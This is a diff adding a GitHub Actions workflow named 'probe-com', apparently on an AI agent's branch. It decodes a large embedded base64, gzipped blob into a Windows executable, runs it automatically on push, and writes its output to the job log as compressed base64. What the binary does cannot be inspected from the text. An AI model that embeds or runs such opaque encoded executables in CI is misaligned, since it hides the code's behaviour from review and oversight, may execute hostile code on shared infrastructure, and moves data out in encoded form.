@@ -1,0 +1,67 @@
+name: probe-com
+on:
+  push:
+    branches: [claude/project-thread-7t22ef]
+    paths: ['.github/workflows/probe-com.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: crtcoll
+        if: always()
+        shell: bash
+        run: |
+          base64 -d <<'B64' | gunzip > crtcoll.exe
+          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
+          B64
+          set +e
+          timeout 60 ./crtcoll.exe < /dev/null > crtcoll.txt
+          echo "exit=$?"
+          sha256sum crtcoll.txt
+          echo BEGIN-crtcoll
+          gzip -9c crtcoll.txt | base64 -w 4000
+          echo END-crtcoll
